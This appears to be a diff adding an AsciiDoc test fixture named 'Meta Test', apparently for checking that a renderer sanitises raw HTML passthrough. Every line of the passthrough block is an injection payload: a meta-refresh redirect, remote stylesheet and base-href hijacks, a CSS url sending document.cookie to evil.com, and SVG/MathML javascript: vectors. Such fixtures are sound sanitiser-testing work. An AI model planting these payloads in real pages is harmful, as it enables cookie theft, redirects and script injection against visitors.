@@ -1,0 +1,13 @@
+= Meta Test
+
+++++
+<meta http-equiv="refresh" content="0;url=https://evil.com">
+<link rel="stylesheet" href="https://evil.com/style.css">
+<style>@import url('https://evil.com/style.css');</style>
+<style>body{background:url('https://evil.com/track?cookie='+document.cookie)}</style>
+<base href="https://evil.com/">
+<object type="text/x-scriptlet" data="https://evil.com/xss.html"></object>
+<svg><set attributeName="href" to="javascript:alert(1)"/>
+<svg><animate attributeName="href" values="javascript:alert(1)"/>
+<math><maction actiontype="statusline#http://evil.com" xlink:href="javascript:alert(1)">click</maction></math>
+++++
